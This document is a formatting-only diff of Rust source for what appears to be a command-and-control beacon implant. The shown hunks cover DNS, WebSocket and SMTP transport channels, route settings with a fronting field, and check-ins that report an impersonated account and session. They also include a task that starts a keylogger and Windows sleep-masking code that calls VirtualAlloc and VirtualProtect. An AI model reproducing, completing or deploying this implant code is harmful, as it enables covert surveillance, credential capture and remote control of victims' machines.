@@ -448,12 +448,8 @@ impl Beacon {
                 .map_err(|e| format!("dns channel: {e}"))?,
             ),
             Transport::Ws => Box::new(
-                crate::ws::WsChannel::new(
-                    server,
-                    &self.cfg.ws_path,
-                    &self.cfg.ws_host_header,
-                )
-                .map_err(|e| format!("websocket channel: {e}"))?,
+                crate::ws::WsChannel::new(server, &self.cfg.ws_path, &self.cfg.ws_host_header)
+                    .map_err(|e| format!("websocket channel: {e}"))?,
             ),
             Transport::Smtp => {
                 // The mail transport: the frames are mailed out and the
@@ -688,10 +684,7 @@ impl Beacon {
         }
         let route = Route {
             primary: primary.to_ascii_lowercase(),
-            fallback: fallback
-                .iter()
-                .map(|f| f.to_ascii_lowercase())
-                .collect(),
+            fallback: fallback.iter().map(|f| f.to_ascii_lowercase()).collect(),
             front: value.str_or("front", ""),
             inspect: value.bool_or("inspect", false),
             http_path: value.str_or("http_path", ""),
@@ -750,7 +743,10 @@ impl Beacon {
         }
         if let Some(state) = crate::post::impersonation() {
             checkin_fields.push(("impersonation", upk::s(&state.identity.account)));
-            checkin_fields.push(("impersonation_session", upk::u(state.identity.session as u64)));
+            checkin_fields.push((
+                "impersonation_session",
+                upk::u(state.identity.session as u64),
+            ));
         }
         let checkin = upk::map(checkin_fields);
         let frame = self.seal(wire::MSG_CHECKIN, &checkin)?;
@@ -805,7 +801,10 @@ impl Beacon {
                     // only make the traffic shape uniform.
                 }
                 other => {
-                    return Err(format!("expected TASK_BATCH, got {}", wire::type_name(other)))
+                    return Err(format!(
+                        "expected TASK_BATCH, got {}",
+                        wire::type_name(other)
+                    ))
                 }
             }
         }
@@ -880,8 +879,10 @@ impl Beacon {
                     let seconds = args.u64_or("seconds", 60);
                     match crate::desktop::keylog(seconds) {
                         Ok(stream) => {
-                            let sid = format!("k-{}", crate::config::hex_encode(
-                                &crate::crypto::random_bytes(4)));
+                            let sid = format!(
+                                "k-{}",
+                                crate::config::hex_encode(&crate::crypto::random_bytes(4))
+                            );
                             self.log(&format!("key logger {sid} started"));
                             let value = upk::map(vec![
                                 ("id", upk::s(&id)),
@@ -1147,7 +1148,8 @@ impl Beacon {
     // -- plumbing --------------------------------------------------------
     fn seal(&mut self, msg_type: u8, value: &Value) -> Result<Vec<u8>, String> {
         let sess = self.session.as_mut().ok_or("no session")?;
-        sess.seal_value(msg_type, value).map_err(|e| format!("seal: {e}"))
+        sess.seal_value(msg_type, value)
+            .map_err(|e| format!("seal: {e}"))
     }
 
     fn open(&mut self, frame: &[u8]) -> Result<(u8, Value), String> {
@@ -1231,7 +1233,14 @@ fn sleep_reveal(mask: &SleepMask) {
     use self::sleep_ffi::*;
     match mask {
         SleepMask::Decommit | SleepMask::Echo => {
-            let _ = unsafe { VirtualAlloc(core::ptr::null_mut(), 0, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE) };
+            let _ = unsafe {
+                VirtualAlloc(
+                    core::ptr::null_mut(),
+                    0,
+                    MEM_COMMIT | MEM_RESERVE,
+                    PAGE_READWRITE,
+                )
+            };
         }
         SleepMask::NoAccess | SleepMask::Echo => {
             let _ = unsafe { VirtualProtect(core::ptr::null_mut(), 0, PAGE_READWRITE, &mut 0) };
@@ -1411,7 +1420,10 @@ mod tests {
         let b = Beacon::new(cfg);
         for _ in 0..200 {
             let v = b.next_interval();
-            assert!((80..=120).contains(&v), "interval {v} outside jitter window");
+            assert!(
+                (80..=120).contains(&v),
+                "interval {v} outside jitter window"
+            );
         }
     }
 }
@@ -1423,8 +1435,18 @@ mod sleep_ffi {
     use std::os::raw::c_void;
     extern "system" {
         pub(super) fn VirtualFree(lpAddress: *mut c_void, dwSize: usize, dwFreeType: u32) -> i32;
-        pub(super) fn VirtualAlloc(lpAddress: *mut c_void, dwSize: usize, flAllocationType: u32, flProtect: u32) -> *mut c_void;
-        pub(super) fn VirtualProtect(lpAddress: *mut c_void, dwSize: usize, flNewProtect: u32, lpflOldProtect: *mut u32) -> i32;
+        pub(super) fn VirtualAlloc(
+            lpAddress: *mut c_void,
+            dwSize: usize,
+            flAllocationType: u32,
+            flProtect: u32,
+        ) -> *mut c_void;
+        pub(super) fn VirtualProtect(
+            lpAddress: *mut c_void,
+            dwSize: usize,
+            flNewProtect: u32,
+            lpflOldProtect: *mut u32,
+        ) -> i32;
     }
 
     pub(super) const MEM_DECOMMIT: u32 = 0x4000;
